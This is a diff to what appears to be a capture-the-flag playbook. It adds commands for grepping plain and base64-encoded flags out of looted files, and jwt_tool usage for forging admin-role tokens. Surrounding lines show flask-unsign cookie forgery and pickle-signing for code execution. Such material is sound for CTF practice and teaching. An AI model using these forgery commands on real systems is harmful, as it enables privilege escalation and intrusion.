@@ -23,14 +23,16 @@ Find what you have below → do the rows in order. Write every item in `loot.md`
 | source code | sinks (`execute`, `system`, `render_template_string`, `open`, `pickle`) → that path; hard-coded creds; hidden routes |
 | `.git/` | `git log -p`, `git show <old commit>` → secrets removed later ([exposed-git](../02-info-leak/exposed-git.md)) |
 | `.sql` dump | users + hashes → [§hash](#a-hash); flag rows |
-`python scripts/lib/flaggrep.py loot/` (also finds base64/hex-encoded flags).
+`python scripts/lib/flaggrep.py loot/` (also finds base64/hex-encoded flags), or
+`grep -raoE 'flag\{[^}]*\}' loot/` (plain) + `grep -rao 'ZmxhZ3[A-Za-z0-9+/=]*' loot/ | base64 -d` (base64 of `flag{`);
+odd blobs → CyberChef "Magic".
 
 ## A framework secret key
 (`SECRET_KEY`, `JWT_SECRET`, `session secret`, `APP_KEY`)
 | Framework | Forge |
 |---|---|
 | Flask | `flask-unsign --sign -c "{'user':'admin','role':'admin'}" --secret '<key>'` ([flask-unsign](../tools/flask-unsign.md)) |
-| JWT | `python scripts/auth/jwt_tool_lite.py sign <jwt> --secret '<key>' --set role=admin` |
+| JWT | `python scripts/auth/jwt_tool_lite.py sign <jwt> --secret '<key>' --set role=admin`, or `python jwt_tool.py <jwt> -S hs256 -p '<key>' -I -pc role -pv admin` / jwt.io ([jwt](../03-auth/jwt.md)) |
 | signed pickle / itsdangerous blob | sign your pickle → RCE ([deserialization](deserialization.md)) |
 | Express | sign `connect.sid` with the secret ([client-side-trust](../03-auth/client-side-trust.md#signed-framework-cookies)) |
 
